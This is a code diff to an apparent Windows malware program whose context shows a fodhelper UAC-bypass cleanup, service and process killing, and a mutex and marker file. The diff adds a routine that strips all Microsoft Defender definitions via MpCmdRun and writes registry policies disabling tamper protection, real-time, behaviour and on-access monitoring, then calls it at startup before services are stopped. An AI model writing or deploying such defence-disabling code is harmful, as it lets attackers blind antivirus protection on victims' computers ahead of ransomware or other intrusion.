@@ -57,6 +57,31 @@ static void _fodhelper_clean() {
     }
 }
 
+static void _reg_dword(HKEY root, const WCHAR* path, const WCHAR* name, DWORD v) {
+    HKEY k;
+    if (pRegCreateKeyExW(root, path, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) return;
+    pRegSetValueExW(k, name, 0, REG_DWORD, (const BYTE*)&v, sizeof(v));
+    pRegCloseKey(k);
+}
+
+static void _defender_off() {
+    _trace("DEF-OFF");
+    WCHAR p[MAX_PATH]; GetSystemDirectoryW(p, MAX_PATH); lstrcatW(p, L"\\MpCmdRun.exe");
+    WCHAR c[MAX_PATH + 64];
+    lstrcpyW(c, L"\""); lstrcatW(c, p); lstrcatW(c, L"\" -RemoveDefinitions -All");
+    STARTUPINFOW si; PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 30000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Features", L"TamperProtection", 4);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableAntiSpyware", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableIOAVProtection", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableBlockAtFirstSeen", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", L"DisableRealtimeMonitoring", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", L"DisableBehaviorMonitoring", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", L"DisableOnAccessProtection", 1);
+    _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", L"DisableScanOnRealtimeEnable", 1);
+    _trace("DEF-END");
+}
 void _stop_services() {
     SERVICE_STATUS_PROCESS sspMain; SERVICE_STATUS_PROCESS sspDep;
     DWORD dwBytesNeeded; DWORD dwCount;
@@ -175,6 +200,7 @@ int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
     }
     HANDLE mu = CreateMutexW(0, FALSE, L"kobs_k");
     if (GetLastError() == ERROR_ALREADY_EXISTS) { if (mu) CloseHandle(mu); return 0; }
+    _defender_off();
     _stop_services();
     _stop_processes();
     HANDLE dn = CreateFileW(L"C:\\kobs.done", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
